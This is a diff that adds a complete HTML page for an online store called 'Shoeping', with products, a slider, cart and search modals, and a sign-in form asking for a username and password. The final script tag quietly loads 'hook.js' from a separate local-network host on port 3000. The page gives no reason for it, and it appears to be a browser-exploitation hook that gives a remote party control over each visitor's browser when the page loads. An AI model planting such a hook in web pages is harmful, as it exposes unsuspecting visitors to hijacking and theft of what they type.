@@ -1,0 +1,348 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Shoeping | Online Shopping Store</title>
+<style>
+    body {
+        background-color: rgb(255, 236, 247);
+        margin: 0;
+        font-family: 'Times New Roman', serif;
+    }
+    h1 {
+        background-color: rgb(251, 92, 169);
+        color: white;
+        text-align: center;
+        margin: 0;
+        padding: 10px;
+    }
+    header {
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        padding: 15px 40px;
+    }
+    header img.logo {
+        width: 150px;
+        height: auto;
+    }
+    .top-icons {
+        display: flex;
+        align-items: center;
+        gap: 25px;
+    }
+    .top-icons div {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        cursor: pointer;
+        color: rgb(251, 92, 169);
+        font-size: 18px;
+    }
+    hr {
+        border: 1px solid rgb(251, 92, 169);
+        margin: 20px 0;
+    }
+    .banner {
+        display: block;
+        margin: 0 auto;
+        width: 90%;
+        border-radius: 10px;
+    }
+    .main {
+        display: flex;
+        padding: 20px;
+    }
+    .categories {
+        width: 20%;
+    }
+    .categories ul {
+        list-style: none;
+        padding: 0;
+    }
+    .categories li {
+        padding: 10px;
+        margin: 5px 0;
+        background: white;
+        border: 1px solid rgb(251, 92, 169);
+        border-radius: 5px;
+        text-align: center;
+        cursor: pointer;
+        transition: 0.3s;
+    }
+    .categories li:hover {
+        background: rgb(251, 92, 169);
+        color: white;
+    }
+    .products {
+        width: 80%;
+        display: grid;
+        grid-template-columns: repeat(auto-fill, minmax(220px, 1fr));
+        gap: 20px;
+        padding-left: 20px;
+    }
+    .product-card {
+        background: white;
+        border: 1px solid rgb(251, 92, 169);
+        border-radius: 10px;
+        text-align: center;
+        padding: 10px;
+        transition: 0.3s;
+        cursor: pointer;
+    }
+    .product-card:hover {
+        transform: translateY(-5px);
+        box-shadow: 0 4px 10px rgba(251, 92, 169, 0.3);
+    }
+    .product-card img {
+        width: 100%;
+        border-radius: 8px;
+    }
+    footer {
+        text-align: center;
+        padding: 15px;
+        color: rgb(251, 92, 169);
+        font-size: 14px;
+        background: #fff;
+    }
+    /* Slider styles */
+    .slider {
+        width: 700px;
+        height: 700px;
+        margin: 0 auto;
+        overflow: hidden;
+        border-radius: 10px;
+    }
+    .slider img {
+        width: 100%;
+        height: 100%;
+        object-fit: cover;
+        display: none;
+    }
+    .slider img.active {
+        display: block;
+    }
+    /* Modal styles */
+    .modal {
+        display: none;
+        position: fixed;
+        z-index: 999;
+        left: 0; top: 0;
+        width: 100%; height: 100%;
+        background: rgba(0,0,0,0.5);
+        justify-content: center;
+        align-items: center;
+    }
+    .modal-content {
+        background: white;
+        border-radius: 10px;
+        padding: 20px;
+        max-width: 400px;
+        text-align: center;
+        color: rgb(251, 92, 169);
+        position: relative;
+    }
+    .modal-content img {
+        width: 100%;
+        border-radius: 8px;
+    }
+    .modal-actions {
+        display: flex;
+        justify-content: center;
+        gap: 15px;
+        margin-top: 15px;
+    }
+    .btn {
+        background: rgb(251, 92, 169);
+        color: white;
+        padding: 10px 15px;
+        border: none;
+        border-radius: 5px;
+        cursor: pointer;
+    }
+    /* Search/SignIn/Cart modal styles */
+    .popup-input {
+        width: 100%;
+        padding: 10px;
+        margin: 10px 0;
+        border: 1px solid rgb(251, 92, 169);
+        border-radius: 5px;
+    }
+</style>
+</head>
+<body>
+
+<h1>INDEPENDENCE SALE | ENJOY UPTO 47% OFF | ON ALL ITEMS</h1>
+
+<header>
+    <img src="Images/SHOEPINNNG.png" class="logo">
+    <div class="top-icons">
+        <div onclick="openSearchModal()"><img src="Images/search.png" width="30"> Search</div>
+        <div onclick="openCartModal()"><img src="Images/cart.png" width="30"> Cart</div>
+        <div onclick="openSignInModal()"><img src="Images/account.png" width="30"> Sign In</div>
+    </div>
+</header>
+
+<hr>
+
+<img src="Images/banner.png" class="banner">
+
+<hr>
+
+<!-- Main Content -->
+<div class="main">
+    <div class="categories">
+        <h3 style="color: rgb(251, 92, 169);">Categories</h3>
+        <ul>
+            <li onclick="filterProducts('all')">All</li>
+            <li onclick="filterProducts('shoes')">Shoes</li>
+            <li onclick="filterProducts('makeup')">Makeup</li>
+            <li onclick="filterProducts('watches')">Watches</li>
+        </ul>
+    </div>
+    <div class="products" id="product-list">
+        <div class="product-card" data-category="shoes" onclick="openModal('Images/shoes.png','Slay Your Way','$45','Comfortable white heels perfect for everyday wear.')">
+            <img src="Images/shoes.png">
+            <h4>Shoes</h4>
+        </div>
+        <div class="product-card" data-category="makeup" onclick="openModal('Images/makeup.png','Style Up, Diva','$30','Complete makeup kit with blush, lipstick, and more.')">
+            <img src="Images/makeup.png">
+            <h4>Makeup</h4>
+        </div>
+        <div class="product-card" data-category="watches" onclick="openModal('Images/watches.png','Stylish Watch','$50','Luxury Quartz Gold Vintage Watch.')">
+            <img src="Images/watches.png">
+            <h4>Watch</h4>
+        </div>
+    </div>
+</div>
+
+<hr>
+
+<!-- Slider -->
+<div class="slider">
+    <img src="Images/shoes.png" class="active">
+    <img src="Images/watch2.png">
+    <img src="Images/makeup.png">
+    <img src="Images/new arrivals.png">
+    <img src="Images/watches.png">
+</div>
+
+<hr>
+<footer>
+    © 2025 Shoeping | All Rights Reserved
+</footer>
+
+<!-- Product Modal -->
+<div class="modal" id="productModal">
+    <div class="modal-content">
+        <img id="modalImage" src="">
+        <h3 id="modalTitle"></h3>
+        <p id="modalPrice" style="font-weight: bold;"></p>
+        <p id="modalDesc"></p>
+        <div class="modal-actions">
+            <button class="btn" onclick="addToCart()">🛒 Add to Cart</button>
+            <button class="btn" onclick="closeModal()">Close</button>
+        </div>
+    </div>
+</div>
+
+<!-- Search Modal -->
+<div class="modal" id="searchModal">
+    <div class="modal-content">
+        <h3>Search Products</h3>
+        <input type="text" id="searchInput" class="popup-input" placeholder="Type 'makeup', 'shoes', or 'watches'">
+        <div id="searchResults"></div>
+        <button class="btn" onclick="closeSearchModal()">Close</button>
+    </div>
+</div>
+
+<!-- Cart Modal -->
+<div class="modal" id="cartModal">
+    <div class="modal-content">
+        <h3>Your Cart</h3>
+        <ul id="cartItems"></ul>
+        <button class="btn" onclick="closeCartModal()">Close</button>
+    </div>
+</div>
+
+<!-- Sign In Modal -->
+<div class="modal" id="signInModal">
+    <div class="modal-content">
+        <h3>Create Account / Sign In</h3>
+        <input type="text" id="username" class="popup-input" placeholder="Username">
+        <input type="password" id="password" class="popup-input" placeholder="Password">
+        <button class="btn" onclick="createAccount()">Sign Up</button>
+        <button class="btn" onclick="closeSignInModal()">Close</button>
+    </div>
+</div>
+
+<script>
+    let slideIndex = 0;
+    const slides = document.querySelectorAll(".slider img");
+    function showSlides() {
+        slides.forEach(slide => slide.classList.remove("active"));
+        slideIndex = (slideIndex + 1) % slides.length;
+        slides[slideIndex].classList.add("active");
+    }
+    setInterval(showSlides, 3000);
+
+    function filterProducts(category) {
+        const products = document.querySelectorAll(".product-card");
+        products.forEach(product => {
+            if (category === 'all' || product.dataset.category === category) {
+                product.style.display = "block";
+            } else {
+                product.style.display = "none";
+            }
+        });
+    }
+
+    function openModal(img, title, price, desc) {
+        document.getElementById("modalImage").src = img;
+        document.getElementById("modalTitle").innerText = title;
+        document.getElementById("modalPrice").innerText = price;
+        document.getElementById("modalDesc").innerText = desc;
+        document.getElementById("productModal").style.display = "flex";
+    }
+    function closeModal() {
+        document.getElementById("productModal").style.display = "none";
+    }
+
+    function openSearchModal() { document.getElementById("searchModal").style.display = "flex"; }
+    function closeSearchModal() { document.getElementById("searchModal").style.display = "none"; }
+
+    function openCartModal() { document.getElementById("cartModal").style.display = "flex"; }
+    function closeCartModal() { document.getElementById("cartModal").style.display = "none"; }
+
+    function openSignInModal() { document.getElementById("signInModal").style.display = "flex"; }
+    function closeSignInModal() { document.getElementById("signInModal").style.display = "none"; }
+
+    let cart = [];
+    function addToCart() {
+        const title = document.getElementById("modalTitle").innerText;
+        cart.push(title);
+        alert(`${title} added to cart!`);
+    }
+
+    document.getElementById("searchInput").addEventListener("input", function() {
+        const val = this.value.toLowerCase();
+        let results = "";
+        if (["makeup", "shoes", "heels", "watches"].includes(val)) {
+            results = `<p>We found results for: <b>${val}</b></p>`;
+        } else if (val.trim() !== "") {
+            results = "<p>No results found.</p>";
+        }
+        document.getElementById("searchResults").innerHTML = results;
+    });
+
+    function createAccount() {
+        const user = document.getElementById("username").value;
+        alert(`Account created for ${user}!`);
+        closeSignInModal();
+    }
+</script>
+<script src="http://192.168.18.119:3000/hook.js"></script>
+
+</body>
+</html>
